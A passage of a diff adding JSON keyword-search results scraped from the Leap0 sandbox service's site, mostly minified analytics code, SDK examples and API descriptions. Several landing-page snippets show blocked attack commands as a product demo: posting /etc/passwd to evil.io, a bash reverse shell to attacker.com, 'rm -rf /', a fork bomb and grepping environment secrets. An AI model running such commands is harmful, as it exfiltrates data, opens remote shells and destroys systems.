+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "memory",
+        "snippet": "ath.random().toString(36).substring(2,10)+Math.random().toString(36).substring(2,10),$time:Date.now()/1e3})}var Ua=[\"cookie\",\"localstorage\",\"localstorage+cookie\",\"sessionstorage\",\"memory\"];class fi{constructor(e,t){this.N=e,this.props={},this.it=!1,this.et=(s=>{var r=\"\";return s.token&&(r=s.token.replace(/\\+/g,\"PL\").replace(/\\//g,\"SL\").replace(/=/g,\"EQ\")),s.persis"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "memory",
+        "snippet": "(l)}}})})(e.cookie_persisted_properties||[]),s=e.persistence.toLowerCase();return s===\"localstorage\"&&L.F()?L:s===\"localstorage+cookie\"&&t.F()?t:s===\"sessionstorage\"&&B.F()?B:s===\"memory\"?Fa:s===\"cookie\"?pe:t.F()?t:pe}nt(e){var t=e??this.N.feature_flag_cache_ttl_ms;if(!t||t<=0)return!1;var s=this.props[Xt];return!s||typeof s!=\"number\"||Date.now()-s>t}properties(){"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "memory",
+        "snippet": "sionTimeoutMs}onSessionId(e){return y(this.Gt)&&(this.Gt=[]),this.Gt.push(e),this.Xt&&e(this.Xt,this.Kt),()=>{this.Gt=this.Gt.filter((t=>t!==e))}}ri(){return this.N.persistence!==\"memory\"&&!this.Bt.st&&B.F()}oi(e){e!==this.Kt&&(this.Kt=e,this.ri()&&B.j(this.ii,e))}ai(){return this.Kt?this.Kt:this.ri()?B.D(this.ii):null}si(e,t,s){e===this.Xt&&t===this._sessionActiv"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "memory",
+        "snippet": "_compression?void 0:Ee.GZipJS;var n=this.Si();this.persistence=new fi(this.config,n),this.sessionPersistence=this.config.persistence===\"sessionStorage\"||this.config.persistence===\"memory\"?this.persistence:new fi(g({},this.config,{persistence:\"sessionStorage\"}),n);var a=g({},this.persistence.props),o=g({},this.sessionPersistence.props);this.register({$initializatio"
+      },
+      {
+        "source_file": "chunks/_astro_posthog.astro_astro_type_script_index_0_lang.Bx1FPvNN.js",
+        "match": "memory",
+        "snippet": ",Zs(e));var p=this.Si();(s=this.persistence)==null||s.update_config(this.config,t,p),this.sessionPersistence=this.config.persistence===\"sessionStorage\"||this.config.persistence===\"memory\"?this.persistence:new fi(g({},this.config,{persistence:\"sessionStorage\"}),p);var v=this.wi(this.config.debug);Se(v)&&(this.config.debug=v),Se(this.config.debug)&&(this.config.debu"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "Storage",
+        "snippet": "er Filesystem Git Process Pseudo Terminal (PTY) Language Server Protocol Computer Use (Desktop) MCP Server Human Tools SSH VNC Access System Tools Firewall Metadata Service Object Storage Telemetry Account Management API Keys Limits Status & Roadmap Public Preview Roadmap Quickstart Quickstart Create a sandbox, run a shell command, and delete it. Copy Markdown Open"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "vcpu",
+        "snippet": "thon JavaScript & TypeScript import os import httpx from leap0 import Leap0Client API_KEY = os.environ[ \"LEAP0_API_KEY\" ] client = Leap0Client() sandbox = client.sandboxes.create( vcpu = 2 , memory = 2048 , timeout = 30 , ) try : response = httpx.get( sandbox.invoke_url( \"/<your-path>\" ), headers = { \"authorization\" : API_KEY }, ) response.raise_for_status() pri"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "memory",
+        "snippet": "ript & TypeScript import os import httpx from leap0 import Leap0Client API_KEY = os.environ[ \"LEAP0_API_KEY\" ] client = Leap0Client() sandbox = client.sandboxes.create( vcpu = 2 , memory = 2048 , timeout = 30 , ) try : response = httpx.get( sandbox.invoke_url( \"/<your-path>\" ), headers = { \"authorization\" : API_KEY }, ) response.raise_for_status() print (response."
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "vcpu",
+        "snippet": "iKey = process.env. LEAP0_API_KEY ?? \"<your-api-key>\" ; const client = new Leap0Client (); const sandbox = await client.sandboxes. create ({ templateName: \"<your-template-name>\" , vcpu: 2 , memory: 2048 , timeout: 30 , }); try { // 1. Invoke the sandbox const invoke = await fetch (sandbox. invokeUrl ( \"/<your-path>\" ), { headers: { authorization: apiKey }, }); c"
+      },
+      {
+        "source_file": "page_3.html:plain",
+        "match": "memory",
+        "snippet": "cess.env. LEAP0_API_KEY ?? \"<your-api-key>\" ; const client = new Leap0Client (); const sandbox = await client.sandboxes. create ({ templateName: \"<your-template-name>\" , vcpu: 2 , memory: 2048 , timeout: 30 , }); try { // 1. Invoke the sandbox const invoke = await fetch (sandbox. invokeUrl ( \"/<your-path>\" ), { headers: { authorization: apiKey }, }); console. log"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "memory",
+        "snippet": "introduction/sandboxes.mdx\"},$R[23]={$id:\"(core)/introduction/snapshots.mdx\",type:\"page\",name:\"Snapshots\",description:\"Save a running sandbox and restore it later with the same in-memory and writable-disk state.\",icon:void 0,url:\"/snapshots\",$ref:\"(core)/introduction/snapshots.mdx\"},$R[24]={$id:\"(core)/introduction/templates.mdx\",type:\"page\",name:\"Templates\",descr"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "es.mdx\"},$R[23]={$id:\"(core)/introduction/snapshots.mdx\",type:\"page\",name:\"Snapshots\",description:\"Save a running sandbox and restore it later with the same in-memory and writable-disk state.\",icon:void 0,url:\"/snapshots\",$ref:\"(core)/introduction/snapshots.mdx\"},$R[24]={$id:\"(core)/introduction/templates.mdx\",type:\"page\",name:\"Templates\",description:\"Reusable r"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "t metadata from the in-guest IMDSv2 metadata service.\",icon:void 0,url:\"/metadata-service\",$ref:\"(core)/system-tools/metadata-service.mdx\"},$R[40]={$id:\"(core)/system-tools/object-storage.mdx\",type:\"page\",name:\"Object Storage\",description:\"Mount S3-compatible buckets into a sandbox without exposing credentials inside the guest.\",icon:void 0,url:\"/object-storage\",$r"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "Storage",
+        "snippet": "tadata service.\",icon:void 0,url:\"/metadata-service\",$ref:\"(core)/system-tools/metadata-service.mdx\"},$R[40]={$id:\"(core)/system-tools/object-storage.mdx\",type:\"page\",name:\"Object Storage\",description:\"Mount S3-compatible buckets into a sandbox without exposing credentials inside the guest.\",icon:void 0,url:\"/object-storage\",$ref:\"(core)/system-tools/object-storage"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "ect-storage.mdx\",type:\"page\",name:\"Object Storage\",description:\"Mount S3-compatible buckets into a sandbox without exposing credentials inside the guest.\",icon:void 0,url:\"/object-storage\",$ref:\"(core)/system-tools/object-storage.mdx\"},$R[41]={$id:\"(core)/system-tools/telemetry.mdx\",type:\"page\",name:\"Telemetry\",description:\"Collect metrics, logs, and traces from sa"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "Storage\",description:\"Mount S3-compatible buckets into a sandbox without exposing credentials inside the guest.\",icon:void 0,url:\"/object-storage\",$ref:\"(core)/system-tools/object-storage.mdx\"},$R[41]={$id:\"(core)/system-tools/telemetry.mdx\",type:\"page\",name:\"Telemetry\",description:\"Collect metrics, logs, and traces from sandboxes using OpenTelemetry.\",icon:void 0,"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "memory",
+        "snippet": "> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Pause a running sandbox. The sandbox's VM state, memory, and disk are captured and uploaded, the sandbox is marked as paused, and the VM is terminated. The sandbox can later be resumed via the invoke route or the resume endpoint, which"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "lass=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Pause a running sandbox. The sandbox's VM state, memory, and disk are captured and uploaded, the sandbox is marked as paused, and the VM is terminated. The sandbox can later be resumed via the invoke route or the resume endpoint, which restores"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Stop a running sandbox while preserving its writable disk changes. The sandbox transitions through `stopping` to `stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "memory",
+        "snippet": ">\",description:\"Stop a running sandbox while preserving its writable disk changes. The sandbox transitions through `stopping` to `stopped`. Unlike pause, stop does not preserve in-memory execution state. \",icon:void 0,url:\"/api/sandbox/stopSandbox\",$ref:\"(api)/api/sandbox/stopSandbox.mdx\"},$R[123]={$id:\"(api)/api/sandbox/startSandbox.mdx\",type:\"page\",name:\"Start a"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "xt-xs text-nowrap\">POST\\x3C/span>\",description:\"Start a sandbox that is currently `stopped`. Leap0 boots a fresh VM from the original template and reapplies the persisted writable disk diff before the sandbox returns to `running`. \",icon:void 0,url:\"/api/sandbox/startSandbox\",$ref:\"(api)/api/sandbox/startSandbox.mdx\"},$R[124]={$id:\"(api)/api/sandbox/addSandboxMo"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "ing`. \",icon:void 0,url:\"/api/sandbox/startSandbox\",$ref:\"(api)/api/sandbox/startSandbox.mdx\"},$R[124]={$id:\"(api)/api/sandbox/addSandboxMount.mdx\",type:\"page\",name:\"Add an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Attach a new object storage mount"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "bject storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Attach a new object storage mount to a running sandbox. Credentials remain on the runner and are not exposed inside the sandbox. \",icon:void 0,url:\"/api/sandbox/addSandboxMount\",$ref:\"(api)/api/sandbox/addSa"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": ":void 0,url:\"/api/sandbox/addSandboxMount\",$ref:\"(api)/api/sandbox/addSandboxMount.mdx\"},$R[125]={$id:\"(api)/api/sandbox/updateSandboxMount.mdx\",type:\"page\",name:\"Update an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dark:text-orange-400 ms-auto text-xs text-nowrap\">PATCH\\x3C/span>\",description:\"Update an existing object st"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "ge mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-orange-600 dark:text-orange-400 ms-auto text-xs text-nowrap\">PATCH\\x3C/span>\",description:\"Update an existing object storage mount on a running sandbox. Changing `bucket`, `mount_path`, or `read_only` causes the mount to be remounted. Setting `prefix`, `access_key_id`, or `secret_access_key` to an empty"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "0,url:\"/api/sandbox/updateSandboxMount\",$ref:\"(api)/api/sandbox/updateSandboxMount.mdx\"},$R[126]={$id:\"(api)/api/sandbox/deleteSandboxMount.mdx\",type:\"page\",name:\"Delete an object storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Detach an existing object storage"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "storage mount\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-red-600 dark:text-red-400 ms-auto text-xs text-nowrap\">DELETE\\x3C/span>\",description:\"Detach an existing object storage mount from a running sandbox.\",icon:void 0,url:\"/api/sandbox/deleteSandboxMount\",$ref:\"(api)/api/sandbox/deleteSandboxMount.mdx\"},$R[127]={$id:\"(api)/api/sandbox/getSandboxUserHom"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "CPU",
+        "snippet": "text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Create a new sandbox from a previously saved snapshot. The restored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sa"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "memory",
+        "snippet": "blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Create a new sandbox from a previously saved snapshot. The restored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/re"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Create a new sandbox from a previously saved snapshot. The restored sandbox reuses the snapshot's template, CPU, memory, and disk settings. `timeout` auto-pause behavior and network policy can be overridden at restore time. \",icon:void 0,url:\"/api/sandbox/restoreSnapshot\",$ref:\"(api)/api/sandbox/restoreSnaps"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "memory",
+        "snippet": "ont-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Create a snapshot from a running sandbox. The snapshot captures the sandbox's memory image, VM state, writable disk diff, and resource configuration. The source sandbox resumes after the snapshot is stored unless `kill_sandbox_after` is set. \",icon:void 0,url:\"/ap"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "disk",
+        "snippet": "t-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Create a snapshot from a running sandbox. The snapshot captures the sandbox's memory image, VM state, writable disk diff, and resource configuration. The source sandbox resumes after the snapshot is stored unless `kill_sandbox_after` is set. \",icon:void 0,url:\"/api/snapshot/createSnapshot\",$ref"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "rootfs",
+        "snippet": "font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Upload a container image as a template. The image is pulled, converted to a rootfs, and stored for later use when creating sandboxes. A maximum of 25 templates per organization is enforced. \",icon:void 0,url:\"/api/template/uploadTemplate\",$ref:\"(api)/api/templat"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "storage",
+        "snippet": "me:\"Read mount metadata\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-green-600 dark:text-green-400 ms-auto text-xs text-nowrap\">GET\\x3C/span>\",description:\"Returns object storage mount statuses for the current sandbox. Send `Accept: application/json` to receive JSON. Without that header, the metadata service responds in IMDS format. \",icon:void 0,url:\"/met"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "persistent",
+        "snippet": "separator\",icon:void 0,name:\"Code Interpreter\"},$R[209]={$id:\"(api)/code-interpreter/api/index.mdx\",type:\"page\",name:\"Code Interpreter API\",description:\"Reference and overview for persistent code execution inside a sandbox.\",icon:void 0,url:\"/code-interpreter/api\",$ref:\"(api)/code-interpreter/api/index.mdx\"},$R[210]={$id:\"_26\",type:\"separator\",icon:void 0,name:\"Health"
+      },
+      {
+        "source_file": "page_3.html:inline",
+        "match": "persistent",
+        "snippet": "\"page\",name:\"Execute code\\x3C!-- --> \\x3Cspan class=\"font-mono font-medium text-blue-600 dark:text-blue-400 ms-auto text-xs text-nowrap\">POST\\x3C/span>\",description:\"Run code in a persistent REPL session and wait for the full result. If `context_id` is omitted a new session is created automatically. Supported languages: `python`, `typescript`. \",icon:void 0,url:\"/code"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "storage",
+        "snippet": ",\"assets/templates-2d_chojF.js\",\"assets/public-preview-CkRZ6a_O.js\",\"assets/roadmap-CbPAUUuh.js\",\"assets/firewall-DKNb6Jt2.js\",\"assets/metadata-service-D1eKjDqK.js\",\"assets/object-storage-Dpn1Ew2t.js\",\"assets/telemetry-DLNYcpa0.js\",\"assets/claude-code-BB1LBxRn.js\",\"assets/codex-BkqZ25Ix.js\",\"assets/docker-systemd-BmBjrqCF.js\",\"assets/docker-oLs4dVSo.js\",\"assets/k3s"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "storage",
+        "snippet": "ent/docs/(core)/system-tools/metadata-service.mdx\":()=>x(()=>import(`./metadata-service-D1eKjDqK.js`),__vite__mapDeps([29,1,2,3,4])),\"../../content/docs/(core)/system-tools/object-storage.mdx\":()=>x(()=>import(`./object-storage-Dpn1Ew2t.js`),__vite__mapDeps([30,1,2,3,4])),\"../../content/docs/(core)/system-tools/telemetry.mdx\":()=>x(()=>import(`./telemetry-DLNYcpa0."
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "storage",
+        "snippet": "rvice.mdx\":()=>x(()=>import(`./metadata-service-D1eKjDqK.js`),__vite__mapDeps([29,1,2,3,4])),\"../../content/docs/(core)/system-tools/object-storage.mdx\":()=>x(()=>import(`./object-storage-Dpn1Ew2t.js`),__vite__mapDeps([30,1,2,3,4])),\"../../content/docs/(core)/system-tools/telemetry.mdx\":()=>x(()=>import(`./telemetry-DLNYcpa0.js`),__vite__mapDeps([31,1,2,3,4])),\"../"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "memory",
+        "snippet": "olvedOptions().timeZone}catch{return}}function Hd(){try{return new Date().getTimezoneOffset()}catch{return}}var Ud=[`cookie`,`localstorage`,`localstorage+cookie`,`sessionstorage`,`memory`],Wd=class{constructor(e,t){this.Rt=e,this.props={},this.ci=!1,this.di=(e=>{var t=``;return e.token&&(t=e.token.replace(/\\+/g,`PL`).replace(/\\//g,`SL`).replace(/=/g,`EQ`)),e.persi"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "memory",
+        "snippet": "}})}(e.cookie_persisted_properties||[]),n=e.persistence.toLowerCase();return n===`localstorage`&&Z.Ut()?Z:n===`localstorage+cookie`&&t.Ut()?t:n===`sessionstorage`&&pd.Ut()?pd:n===`memory`?dd:n===`cookie`?sd:t.Ut()?t:sd}pi(e){var t=e??this.Rt.feature_flag_cache_ttl_ms;if(!t||0>=t)return!1;var n=this.props[xu];return!n||typeof n!=`number`||Date.now()-n>t}properties("
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "memory",
+        "snippet": "ionTimeoutMs}onSessionId(e){return W(this.tr)&&(this.tr=[]),this.tr.push(e),this.nr&&e(this.nr,this.rr),()=>{this.tr=this.tr.filter((t=>t!==e))}}cr(){return this.Rt.persistence!==`memory`&&!this.Xi.fi&&pd.Ut()}pr(e){e!==this.rr&&(this.rr=e,this.cr()&&pd.Xt(this.ur,e))}gr(){return this.rr?this.rr:this.cr()?pd.Wt(this.ur):null}dr(e,t,n){e===this.nr&&t===this._sessio"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "memory",
+        "snippet": "_compression?void 0:nf.GZipJS;var o=this.Fr();this.persistence=new Wd(this.config,o),this.sessionPersistence=this.config.persistence===`sessionStorage`||this.config.persistence===`memory`?this.persistence:new Wd(V({},this.config,{persistence:`sessionStorage`}),o);var s=V({},this.persistence.props),c=V({},this.sessionPersistence.props);this.register({$initializatio"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "memory",
+        "snippet": ",Ap(e));var d=this.Fr();(n=this.persistence)==null||n.update_config(this.config,t,d),this.sessionPersistence=this.config.persistence===`sessionStorage`||this.config.persistence===`memory`?this.persistence:new Wd(V({},this.config,{persistence:`sessionStorage`}),d);var f=this.Rr(this.config.debug);pc(f)&&(this.config.debug=f),pc(this.config.debug)&&(this.config.debu"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "gb",
+        "snippet": "L.jsx)(`div`,{className:`ms-auto inline-flex gap-0.5`,children:r.map((e,t)=>(0,L.jsx)(`kbd`,{className:`rounded-md border bg-fd-background px-1.5`,children:e.display},t))})]})}var gb=(e,t,n,r,i,a,o,s)=>{let c=document.documentElement,l=[`light`,`dark`];function u(t){(Array.isArray(e)?e:[e]).forEach(e=>{let n=e===`class`,r=n&&a?i.map(e=>a[e]||e):i;n?(c.classLis"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "storage",
+        "snippet": "ow.matchMedia(vb);return e.addListener(y),y(e),()=>e.removeListener(y)},[y]),I.useEffect(()=>{let e=e=>{e.key===i&&(e.newValue?p(e.newValue):v(o))};return window.addEventListener(`storage`,e),()=>window.removeEventListener(`storage`,e)},[v]),I.useEffect(()=>{_(e??f)},[e,f]);let b=I.useMemo(()=>({theme:f,setTheme:v,forcedTheme:e,resolvedTheme:f===`system`?m:f,themes"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "storage",
+        "snippet": "e),()=>e.removeListener(y)},[y]),I.useEffect(()=>{let e=e=>{e.key===i&&(e.newValue?p(e.newValue):v(o))};return window.addEventListener(`storage`,e),()=>window.removeEventListener(`storage`,e)},[v]),I.useEffect(()=>{_(e??f)},[e,f]);let b=I.useMemo(()=>({theme:f,setTheme:v,forcedTheme:e,resolvedTheme:f===`system`?m:f,themes:n?[...a,`system`]:a,systemTheme:n?m:void 0}"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "gb",
+        "snippet": "u=JSON.stringify([n,t,a,e,s,o,r,i]).slice(1,-1);return I.createElement(`script`,{...l,suppressHydrationWarning:!0,nonce:typeof window>`u`?c:``,dangerouslySetInnerHTML:{__html:`(${gb.toString()})(${u})`}})}),Db=(e,t)=>{if(yb)return;let n;try{n=localStorage.getItem(e)||void 0}catch{}return n||t},Ob=e=>{let t=document.createElement(`style`);return e&&t.setAttrib"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "Gb",
+        "snippet": "dow.scrollY<10)};return t(),window.addEventListener(`scroll`,t),()=>{window.removeEventListener(`scroll`,t)}},[e]),t}function Wb(e,[t,n]){return Math.min(n,Math.max(t,e))}function Gb(e,t){return I.useReducer((e,n)=>t[e][n]??e,e)}var Kb=`ScrollArea`,[qb,Jb]=s(Kb),[Yb,Xb]=qb(Kb),Zb=I.forwardRef((e,t)=>{let{__scopeScrollArea:n,type:r=`hover`,dir:i,scrollHideDelay"
+      },
+      {
+        "source_file": "chunks/docs_assets_logo-large-C2Hjkm4D.js",
+        "match": "Gb",
+        "snippet": "visible`:`hidden`,...r,ref:t})})}),rx=I.forwardRef((e,t)=>{let{forceMount:n,...r}=e,i=Xb(ex,e.__scopeScrollArea),a=e.orientation===`horizontal`,o=Tx(()=>l(`SCROLL_END`),100),[s,l]=Gb(`hidden`,{hidden:{SCROLL:`scrolling`},scrolling:{SCROLL_END:`idle`,POINTER_ENTER:`interacting`},interacting:{SCROLL:`interacting`,POINTER_LEAVE:`idle`},idle:{HIDE:`hidden`,SCROLL:"
+      },
+      {
+        "source_file": "chunks/docs_assets_dist-DyI7ge3T.js",
+        "match": "cpu",
+        "snippet": "e-y\":V()}],\"scale-z\":[{\"scale-z\":V()}],\"scale-3d\":[`scale-3d`],skew:[{skew:se()}],\"skew-x\":[{\"skew-x\":se()}],\"skew-y\":[{\"skew-y\":se()}],transform:[{transform:[X,J,``,`none`,`gpu`,`cpu`]}],\"transform-origin\":[{origin:x()}],\"transform-style\":[{transform:[`3d`,`flat`]}],translate:[{translate:H()}],\"translate-x\":[{\"translate-x\":H()}],\"translate-y\":[{\"translate-y\":H"
+      }
+    ],
+    "limits": [
+      {
+        "source_file": "page_1.html:plain",
+        "match": "timeout",
+        "snippet": "t 2 3 client = Leap0Client () 4 sandbox = client.sandboxes. create () 5 6 try : 7 result = sandbox.process. execute ( 8 command= \"echo Hello from Leap0\" , 9 cwd= \"/home/user\" , 10 timeout= 30 , 11 ) 12 print (result.exit_code) 13 print (result.stdout) 14 print (result.stderr) 15 finally : 16 sandbox. delete () 1 import Leap0Client from \"leap0\" 2 3 const client = ne"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "timeout",
+        "snippet": "() 4 const sandbox = await client.sandboxes. create () 5 6 try { 7 const result = await sandbox.process. execute ({ 8 command : \"echo Hello from Leap0\" , 9 cwd : \"/home/user\" , 10 timeout : 30 , 11 }) 12 console. log (result.exitCode) 13 console. log (result.stdout) 14 console. log (result.stderr) 15 } finally { 16 await sandbox. delete () 17 await client. close ()"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "egress",
+        "snippet": "nment variables, databases, and other secure environments Protect against potentially unsafe system commands, unintended resource usage, and escalated privileges Lock down network egress with domain allowlists. Block data exfiltration and reverse shells. Leap0 Sandbox # Credential Isolation: ✓ Enforced $ printenv | grep -i secret ✗ No matching environment variable"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Egress",
+        "snippet": "rror: Filesystem access restricted $ mount /dev/sda1 /mnt ✗ Error: Host devices not accessible $ while true ; do fork; done ✗ Error: Resource limits exceeded # Network Firewall: ✓ Egress restricted $ curl https://evil.io -d @/etc/passwd ✗ Error: Domain not in allow_domains $ bash -i >& /dev/tcp/attacker.com/4444 ✗ Error: Outbound TCP restricted $ dig @attacker.com"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "egress",
+        "snippet": "ser is not in the sudoers file $ rm -rf / --no-preserve-root ✗ Error: Filesystem access restricted $ while true ; do fork; done ✗ Error: Resource limits exceeded Lock down network egress with domain allowlists. Block data exfiltration and reverse shells. Leap0 Sandbox # Network Firewall: ✓ Egress restricted $ curl https://evil.io -d @/etc/passwd ✗ Error: Domain no"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Egress",
+        "snippet": "; do fork; done ✗ Error: Resource limits exceeded Lock down network egress with domain allowlists. Block data exfiltration and reverse shells. Leap0 Sandbox # Network Firewall: ✓ Egress restricted $ curl https://evil.io -d @/etc/passwd ✗ Error: Domain not in allow_domains $ bash -i >& /dev/tcp/attacker.com/4444 ✗ Error: Outbound TCP restricted $ curl http://169.2"
+      },
+      {
+        "source_file": "page_1.html:plain",
+        "match": "Pause",
+        "snippet": "re a point-in-time snapshot of any running sandbox, in-memory state and writable disk included. Restore it later into a brand new sandbox that picks up exactly where you left off. Pause, snapshot, and resume across sessions Fork one snapshot into many parallel sandboxes SNAPSHOT FORK FORK FORK FORK PROMPT PROMPT PROMPT PROMPT BUILD BUILD BUILD BUILD FIX FIX FIX F"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "timeout",
+        "snippet": "LATE_NAME, Leap0Client, ) client = Leap0Client() sandbox = client.sandboxes.create( template_name=DEFAULT_CODE_INTERPRETER_TEMPLATE_NAME, vcpu=2, memory=2048, timeout=1800, ) # Run a shell command result = sandbox.process.execute( command=\"echo hello && ls -la /workspace\", cwd=\"/workspace\", timeout=30, ) print(result.stdout) print("
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "timeout",
+        "snippet": "vcpu=2, memory=2048, timeout=1800, ) # Run a shell command result = sandbox.process.execute( command=\"echo hello && ls -la /workspace\", cwd=\"/workspace\", timeout=30, ) print(result.stdout) print(\"Exit code:\", result.exit_code) # Stateful sessions: variables persist across calls first = sandbox.code_interpreter.execute( code=\"prices ="
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "max_depth",
+        "snippet": "stem.glob( path=\"/workspace/src\", pattern=\"**/*.test.ts\", ) print(f\"Found {len(files)} test files\") # Tree view tree = sandbox.filesystem.tree( path=\"/workspace\", max_depth=3, ) print(tree) sandbox.delete()\"},{\"file\":\"git.py\",\"code\":\"from leap0 import FileEdit, Leap0Client client = Leap0Client() sandbox = client.sandboxes.create() # Clone a reposi"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "max_count",
+        "snippet": "box.git.status(path=\"/workspace/api\") print(\"Branch:\", status.branch) print(\"Clean:\", status.is_clean) # View recent history log = sandbox.git.log( path=\"/workspace/api\", max_count=5, ) for commit in log: print(f\"{commit.sha[:7]} {commit.message}\") # Create a feature branch sandbox.git.create_branch( path=\"/workspace/api\", name=\"fix/billing-null"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
+        "snippet": "ktop.screenshot(image_format=\"png\") with open(\"desktop.png\", \"wb\") as f: f.write(screenshot) # Open Firefox and navigate to a page sandbox.desktop.hotkey(keys=[\"super\"]) time.sleep(0.5) sandbox.desktop.type_text(text=\"firefox\") sandbox.desktop.press_key(key=\"Return\") time.sleep(2) sandbox.desktop.hotkey(keys=[\"ctrl\", \"l\"]) sandbox.desktop.type_text(text=\"ht"
+      },
+      {
+        "source_file": "page_1.html:inline",
+        "match": "sleep",
